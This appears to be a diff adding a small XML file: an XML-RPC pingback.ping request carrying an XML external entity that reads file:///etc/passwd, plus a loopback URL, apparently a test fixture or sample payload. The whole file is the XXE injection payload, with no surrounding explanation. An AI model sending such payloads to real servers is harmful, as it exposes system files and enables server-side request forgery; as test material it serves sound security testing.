@@ -1,0 +1,9 @@
+<?xml version="1.0"?>
+<!DOCTYPE methodCall [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>
+<methodCall>
+  <methodName>pingback.ping</methodName>
+  <params>
+    <param><value><string>&xxe;</string></value></param>
+    <param><value><string>http://127.0.0.1/</string></value></param>
+  </params>
+</methodCall>
